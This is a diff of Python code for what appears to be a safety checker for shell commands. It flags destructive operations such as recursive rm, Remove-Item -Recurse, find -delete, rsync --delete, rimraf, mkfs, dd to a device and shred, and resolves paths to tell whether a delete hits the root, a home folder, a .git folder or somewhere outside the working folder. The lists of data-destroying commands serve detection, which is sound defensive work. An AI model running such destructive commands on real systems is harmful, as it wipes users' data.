+_DEVICE_WRITERS = frozenset({"mkfs", "mke2fs", "mkswap", "wipefs", "format-volume", "clear-disk"})
+_HARMLESS_DEVICES = ("/dev/null", "/dev/zero", "/dev/stdout", "/dev/stderr", "/dev/tty", "/dev/fd/")
+_MAX_DELETE_READINGS = 256  # paths of one command judged; a command with more counts as reaching outside
+
+
+def _rm_targets(words: Iterable[str]) -> list[str] | None:
+    """The paths a Bash rm removes recursively (-r, -R, --recursive or a start of it, anywhere among its words, as
+    GNU getopt reads them); None when it is not recursive."""
+    recursive, targets, options = False, [], True
+    for word in words:
+        if options and word == "--":
+            options = False
+        elif options and word.startswith("--"):
+            name = word[2:].partition("=")[0].lower()
+            recursive = recursive or bool(name) and "recursive".startswith(name)
+        elif options and word.startswith("-") and len(word) > 1:
+            recursive = recursive or "r" in word[1:] or "R" in word[1:]
+        else:
+            targets.append(word)
+    return targets if recursive else None
+
+
+def _remove_item_targets(words: list[str]) -> list[str] | None:
+    """The paths PowerShell's Remove-Item removes with -Recurse; None without it, or with -WhatIf."""
+    recursive, targets = False, []
+    i = 0
+    while i < len(words):
+        word = words[i]
+        i += 1
+        if not (word.startswith("-") and len(word) > 1):
+            targets.extend(part for part in word.split(",") if part)
+            continue
+        name, colon, value = word[1:].partition(":")
+        name = name.lower()
+        if "recurse".startswith(name):
+            recursive = value.lower() not in ("$false", "0") if colon else True
+        elif len(name) > 1 and "whatif".startswith(name):
+            return None  # nothing is removed
+        elif any(full.startswith(name) for full in _REMOVE_ITEM_SWITCHES):
+            continue
+        elif any(full.startswith(name) for full in _REMOVE_ITEM_VALUES):
+            if not colon and i < len(words):
+                value, i = words[i], i + 1
+            if any(full.startswith(name) for full in _REMOVE_ITEM_PATHS):
+                targets.extend(part for part in value.split(",") if part)
+    return targets if recursive else None
+
+
+def _find_starts(words: list[str]) -> list[str]:
+    """What find reaches: the folders it searches (the words before its first test, past -H, -L, -P, -O<n> and
+    -D <x>; "." for none, as GNU find takes it), or, when it tests what it finds (-name, -type ...), a
+    child of each ("./_"): it then removes some of the folder's entries, not the folder."""
+    i = 0
+    while i < len(words) and (words[i] in _FIND_LEADING or words[i].startswith("-O") or words[i] == "-D"):
+        i += 2 if words[i] == "-D" else 1
+    starts = []
+    for word in words[i:]:
+        if word.startswith("-") or word in ("(", "!", ","):
+            break
+        starts.append(word)
+    starts = starts or ["."]
+    if any(word in _FIND_TESTS or word.startswith("-newer") for word in words[i + len(starts):]):
+        return [start.rstrip("/\\") + "/_" for start in starts]
+    return starts
+
+
+def _find_deletes(words: list[str]) -> bool:
+    """Whether find deletes what it finds: -delete, or -exec (and the like) of a program that deletes."""
+    for at, word in enumerate(words):
+        if word == "-delete":
+            return True
+        if word in _FIND_RUNNERS and at + 1 < len(words) and _program_name(words[at + 1]) in _FIND_DELETERS:
+            return True
+    return False
+
+
+def _rimraf_targets(program: str, words: list[str]) -> list[str] | None:
+    """The paths rimraf removes, run by its name or through a package runner (npx rimraf dist); None otherwise."""
+    if program in _RUNNER_SUBCOMMANDS:
+        subcommand = _positional(words)[:1]
+        if not subcommand or subcommand[0].lower() not in _RUNNER_SUBCOMMANDS[program]:
+            return None
+        words = words[words.index(subcommand[0]) + 1:]
+        program = "npx"
+    if program in _PACKAGE_RUNNERS:
+        package = _positional([word for word in words if word != "--"], _RUNNER_VALUES)[:1]
+        if not package or package[0].lower().partition("@")[0] != "rimraf":
+            return None
+        words = words[words.index(package[0]) + 1:]
+    elif program != "rimraf":
+        return None
+    return [word for word in words if not word.startswith("-")]
+
+
+def _deleted(command: _Command) -> tuple[str, list[str]] | None:
+    """What a command removes recursively, as (what removes it, its paths); None when it removes nothing so."""
+    program, words, shell = command.program, list(command.words), command.shell
+    targets = None
+    if program == "rm" and shell == "bash":
+        targets = _rm_targets(words)
+    elif program in _REMOVE_ITEM or program in _REMOVE_ITEM_ALIASES and shell == "powershell" and not any(
+            word.lower() == "/s" for word in words):
+        targets = _remove_item_targets(words)
+    elif program in ("rd", "rmdir", "del", "erase") and any(word.lower() == "/s" for word in words):
+        targets = [word for word in words if not _CMD_SWITCH.fullmatch(word)]  # cmd's /s: the whole tree
+    elif program == "find":
+        targets = _find_starts(words) if _find_deletes(words) else None
+    elif program == "rsync":
+        if any(word in ("--del", "--delete") or word.startswith("--delete-") for word in words):
+            destination = _positional(words, _RSYNC_VALUES)[-1:]
+            targets = [word for word in destination if not _REMOTE_WORD.search(word)]  # another machine's: not here
+    else:
+        targets = _rimraf_targets(program, words)
+    if targets is None:
+        return None
+    what = f"program '{program}'" + (" with --delete" if program == "rsync" else "")
+    return what, targets
+
+
+# ---- where a path lands ----
+
+class _Place(NamedTuple):
+    """Where a path lands: what it starts from, and its parts below that.
+
+    anchor: "/" (the root), a drive or a provider ("c:", "hkcu:"), "//host/share", "~" (the home folder),
+            "~user" (another user's), "temp" (a temporary folder's variable), "." (the working folder), or
+            "?" (a path the reader cannot work out).
+    up:     how many times ".." climbs above the anchor (the root's ".." is the root).
+    """
+
+    anchor: str
+    parts: tuple[str, ...]
+    up: int = 0
+
+
+_LEADING_VARIABLE = LazyPattern(r"(?:\$\{?(?:env:)?([A-Za-z_][A-Za-z0-9_]*)\}?|%([A-Za-z_][A-Za-z0-9_]*)%)"
+                                r"(?=[\\/]|$)", re.IGNORECASE)
+_DRIVE_START = LazyPattern(r"([A-Za-z][A-Za-z0-9]*):(?=[\\/]|$)")
+_HOME_NAMES = frozenset({"home", "userprofile"})
+_TEMP_NAMES = frozenset({"tmpdir", "tmp", "temp", "runner_temp"})
+_WILDCARDS = "*?["
+# Temporary folders, as the parts after a root ("/"), after a drive, and after the home folder: a delete of
+# anything inside one is ordinary (cc-safety-net's list: /tmp, /var/tmp, macOS's /private/tmp, /private/var/tmp
+# and per-user folder, Windows' TEMP and TMP). "*" is any one part.
+_TEMP_AFTER_ROOT = (("tmp",), ("var", "tmp"), ("private", "tmp"), ("private", "var", "tmp"), ("var", "folders"),
+                    ("private", "var", "folders"), ("dev", "shm"))
+_TEMP_AFTER_A_DRIVE = (("windows", "temp"), ("temp",), ("tmp",), ("users", "*", "appdata", "local", "temp"))
+_TEMP_AFTER_HOME = (("appdata", "local", "temp"),)
+
+
+def _place(text: str) -> _Place:
+    """Where one reading of a path lands, as far as its text says (_Place)."""
+    text = text.translate(_UNQUOTED_GLOBS)
+    if any(mark in text for mark in (_SUBST, _GROUP, _UNKNOWN, "`")):
+        return _Place("?", ())
+    anchor, rest = ".", text
+    variable = _LEADING_VARIABLE.match(text)
+    drive = _DRIVE_START.match(text)
+    if text == "~" or text[:2] in ("~/", "~\\"):
+        anchor, rest = "~", text[1:]
+    elif text.startswith("~"):
+        anchor, rest = "~user", _split_first(text)[2]
+    elif variable:
+        name = (variable.group(1) or variable.group(2)).lower()
+        anchor = "~" if name in _HOME_NAMES else "temp" if name in _TEMP_NAMES else "." if name == "pwd" else "?"
+        rest = text[variable.end():]
+    elif text[:1] in ("$", "%"):
+        return _Place("?", ())
+    elif text[:2] in ("//", "\\\\", "/\\", "\\/"):
+        parts = [part for part in re.split(r"[\\/]+", text) if part]
+        return _resolved_place("//" + "/".join(part.lower() for part in parts[:2]), parts[2:])
+    elif text[:1] in ("/", "\\"):
+        anchor = "/"
+    elif drive:
+        anchor, rest = drive.group(1).lower() + ":", text[drive.end():]
+    elif re.match(r"[A-Za-z][A-Za-z0-9]*:", text):
+        return _Place("?", ())  # c:file, a path from wherever drive c: was left: not known here
+    if anchor == "?":
+        return _Place("?", ())
+    return _resolved_place(anchor, [part for part in re.split(r"[\\/]+", rest) if part])
+
+
+def _split_first(text: str) -> tuple[str, str, str]:
+    """"~bob/x" as ("~bob", "/", "x")."""
+    parts = re.split(r"([\\/])", text, maxsplit=1)
+    return (parts[0], parts[1], parts[2]) if len(parts) == 3 else (text, "", "")
+
+
+def _resolved_place(anchor: str, parts: list[str]) -> _Place:
+    """The place with "." left out and each ".." taking the part before it away."""
+    kept: list[str] = []
+    up = 0
+    for part in parts:
+        if part == "." or not part:
+            continue
+        if part == "..":
+            if kept:
+                kept.pop()
+            elif anchor not in ("/",) and not anchor.endswith(":") and not anchor.startswith("//"):
+                up += 1
+            continue
+        kept.append(part)
+    return _Place(anchor, tuple(kept), up)
+
+
+class _WorkFolder(NamedTuple):
+    """The working folder a delete is judged against: a full path, and whether it is Windows' (where names are
+    compared whatever their case)."""
+
+    place: _Place
+    windows: bool
+    home: tuple[str, ...] | None  # the home folder its path shows (/home/NAME, /Users/NAME, C:\\Users\\NAME)
+
+
+@functools.lru_cache(maxsize=_READINGS_KEPT)
+def _working_folder(folder: str) -> _WorkFolder | None:
+    """The folder run_as names, read as a full path; None for none, one that could not be read, or one that is
+    not a full path."""
+    if not folder or folder == _UNKNOWN:
+        return None
+    place = _place(folder)
+    if place.anchor in ("?", ".", "~", "~user", "temp") or place.up:
+        return None
+    windows = place.anchor != "/" or "\\" in folder
+    return _WorkFolder(place, windows, _home_in(place))
+
+
+def _home_in(place: _Place) -> tuple[str, ...] | None:
+    """The parts of the home folder a full path is in, when its shape says (/home/NAME, /Users/NAME, /root,
+    C:\\Users\\NAME); None otherwise."""
+    lowered = [part.lower() for part in place.parts]
+    if place.anchor == "/" and lowered[:1] == ["root"]:
+        return place.parts[:1]
+    if lowered[:1] in (["home"], ["users"]) and len(lowered) >= 2:
+        return place.parts[:2]
+    return None
+
+
+def _starts_with(parts: tuple[str, ...], start: tuple[str, ...], windows: bool) -> bool:
+    if len(parts) < len(start):
+        return False
+    if windows:
+        return all(a.lower() == b.lower() for a, b in zip(parts, start))
+    return parts[:len(start)] == start
+
+
+def _in_temp(parts: tuple[str, ...], starts: tuple[tuple[str, ...], ...]) -> bool:
+    """Whether the parts are inside (not equal to) one of the temporary folders `starts` names."""
+    lowered = [part.lower() for part in parts]
+    return any(len(lowered) > len(start) and all(want in ("*", have) for want, have in zip(start, lowered))
+               for start in starts)
+
+
+def _is_root_or_home(place: _Place) -> bool:
+    """The root of a drive, the folder of the home folders, or a home folder (by the shape of its path)."""
+    lowered = [part.lower() for part in place.parts]
+    if not lowered:
+        return True
+    if place.anchor == "/" and lowered == ["root"]:
+        return True
+    return lowered[0] in ("home", "users") and len(lowered) <= 2
+
+
+def _all_its_entries(parts: tuple[str, ...]) -> tuple[str, ...]:
+    """The parts of the folder a path stands for: a last part of nothing but wildcards ("*", "?*") names every
+    entry of the folder before it, which is that folder's own case; "dist*" names some of them."""
+    if parts and all(ch in "*?" for ch in parts[-1]):
+        return parts[:-1]
+    return parts
+
+
+def _delete_rule(place: _Place, folder: _WorkFolder | None) -> tuple[str, str] | None:
+    """The rule a recursive delete of this place falls under, and why, or None when it is ordinary."""
+    if place.anchor == "?":
+        return _OUTSIDE, "a path the reader cannot work out"
+    if any(part.lower().rstrip(". ") == ".git" or part.startswith(".") and any(ch in part for ch in _WILDCARDS)
+           for part in place.parts):
+        return _GIT_FOLDER, "which may be a .git folder"
+    whole = _all_its_entries(place.parts)
+    if place.anchor == "temp":
+        return None if place.parts and not place.up else (_OUTSIDE, "a temporary folder itself, or above one")
+    if place.anchor == "~user":
+        return (_ROOT_OR_HOME, "a home folder") if not whole else (_OUTSIDE, "outside the working folder")
+    if place.anchor == "~":
+        if folder is not None and folder.home is not None and not place.up:
+            return _full_path_rule(_Place(folder.place.anchor, folder.home + place.parts), place, folder)
+        if not whole or place.up:
+            return _ROOT_OR_HOME, "the home folder or the folder above it"
+        if _in_temp(place.parts, _TEMP_AFTER_HOME):
+            return None
+        return _OUTSIDE, "outside the working folder"
+    if place.anchor == ".":
+        if not whole and not place.up:
+            if folder is not None and _is_root_or_home(folder.place):
+                return _ROOT_OR_HOME, "the working folder, which is the root or a home folder"
+            return _WORKDIR, "the working folder itself"
+        if folder is None:
+            return (_OUTSIDE, "above the working folder") if place.up else (_NO_WORKDIR, "and the working folder "
+                                                                                        "is not known")
+        if _is_root_or_home(folder.place):
+            return _OUTSIDE, "in a working folder that is the root or a home folder"
+        kept = folder.place.parts[:max(len(folder.place.parts) - place.up, 0)]
+        return _full_path_rule(_Place(folder.place.anchor, kept + place.parts), place, folder)
+    return _full_path_rule(place, place, folder)
+
+
+def _full_path_rule(place: _Place, written: _Place, folder: _WorkFolder | None) -> tuple[str, str] | None:
+    """_delete_rule for a full path. `written` is the place as the word wrote it, before it was put in the
+    working folder or the home folder."""
+    anchor, parts = place.anchor, place.parts
+    if anchor == "/" and _in_temp(parts, _TEMP_AFTER_ROOT):
+        return None
+    if anchor == "/" and folder is not None and folder.place.anchor != "/":
+        # Git Bash and MSYS read /c/x as C:\x, and /x as the root of the drive the line is on.
+        if parts and len(parts[0]) == 1 and parts[0].isalpha():
+            anchor, parts = parts[0].lower() + ":", parts[1:]
+        else:
+            anchor = folder.place.anchor
+    if anchor != "/" and not anchor.startswith("//") and _in_temp(parts, _TEMP_AFTER_A_DRIVE):
+        return None
+    whole = _Place(anchor, _all_its_entries(parts))
+    if _is_root_or_home(whole):
+        return _ROOT_OR_HOME, "the root or a home folder"
+    if folder is not None and not _is_root_or_home(folder.place):
+        windows = folder.windows
+        same_anchor = anchor.lower() == folder.place.anchor.lower() if windows else anchor == folder.place.anchor
+        if same_anchor and _starts_with(whole.parts, folder.place.parts, windows):
+            if len(whole.parts) == len(folder.place.parts):
+                return _WORKDIR, "the working folder itself"
+            return None
+    if folder is None and written.anchor == ".":
+        return _NO_WORKDIR, "and the working folder is not known"
+    return _OUTSIDE, "outside the working folder"
+
+
+def _target_rule(word: str, shell: str, values: dict[str, list[str]], folder: _WorkFolder | None,
+                 budget: list[int]) -> tuple[str, str] | None:
+    """The worst rule any reading of one target word falls under (_DELETE_RULES's order)."""
+    readings = _resolved(word, shell, values)
+    readings = readings[1:] if len(readings) > 1 else readings  # what the line sets its names to, when it does
+    if shell == "bash":
+        readings = (*readings, *(alternative for reading in readings for alternative in _brace_alternatives(reading)))
+    worst = None
+    for reading in readings:
+        budget[0] -= 1
+        if budget[0] < 0:
+            return _OUTSIDE, "one of more paths than the reader follows"
+        parts = reading.split(",") if shell == "powershell" else [reading]
+        for part in parts:
+            found = _delete_rule(_place(part), folder)
+            if found is not None and (worst is None or _DELETE_RULES.index(found[0]) < _DELETE_RULES.index(worst[0])):
+                worst = found
+    return worst
+
+
+def _destructive(command: _Command, earlier: list[_Command], values: dict[str, list[str]],
+                 folder: str) -> tuple[str, str] | None:
+    """The rule of DESTRUCTIVE_RULES this command falls under, and the evidence; None when it destroys nothing
+    the class is about. folder: the working folder (run_as), "" when none was given."""
+    program, words = command.program, list(command.words)
+    if program in ("git", "git-filter-repo"):
+        rest = words[len(_leading_options(words, _GIT_OPTIONS_WITH_VALUE)):] if program == "git" else ["filter-repo"]
+        rule = _git_rule(rest[0].lower(), rest[1:]) if rest else None
+        shown = " ".join(_shortened(word) for word in rest[:3])
+        return (rule, f"program 'git' with '{shown}'") if rule else None
+    if program == "gh":
+        rule = _gh_rule(words)
+        return (rule, f"program 'gh' with '{' '.join(_shortened(word) for word in words[:3])}'") if rule else None
+    if program in _DEVICE_WRITERS or program.startswith("mkfs."):
+        return "destructive.fs.device-write", f"program '{program}'"
+    if program == "dd":
+        device = next((word for word in words if word.lower().startswith("of=") and (
+            word[3:].startswith("/dev/") and not word[3:].startswith(_HARMLESS_DEVICES)
+            or word[3:].replace("/", "\\").startswith("\\\\.\\"))), None)
+        return ("destructive.fs.device-write", f"program 'dd' with '{_shortened(device)}'") if device else None
+    if program == "shred" and not all(word in ("--help", "--version") for word in words):
+        return "destructive.fs.shred", "program 'shred'"
+    deleted = _deleted(command)
+    if deleted is None:
+        return None
+    what, targets = deleted
+    targets = [word for word in targets if word not in ("{}",) or command.fed is None]
+    if command.fed is not None:
+        # xargs or parallel hand on what the pipeline gives them: a find's folders, or text not known here.
+        feeder = earlier[0] if earlier else None
+        if feeder is not None and feeder.program == "find" and feeder.position == 0:
+            targets.extend(_find_starts(list(feeder.words)))
+        else:
+            targets.append(_SUBST)
+    work = _working_folder(folder)
+    budget = [_MAX_DELETE_READINGS]
+    worst = None
+    for word in targets:
+        found = _target_rule(word, command.shell, values, work, budget)
+        if found is not None and (worst is None or _DELETE_RULES.index(found[0]) < _DELETE_RULES.index(worst[1][0])):
+            worst = (word, found)
+    if worst is None:
+        return None
+    word, (rule, why) = worst
+    # A find that tests what it finds is judged by a child of its folder (_find_starts); the folder is shown.
+    shown = "what the pipeline hands it" if word == _SUBST else f"'{_shortened(word.removesuffix('/_'))}'"
+    return rule, f"{what} removes {shown}, {why}"
 
 
 # ---- the policy's "command" section ------------------------------------------------------------
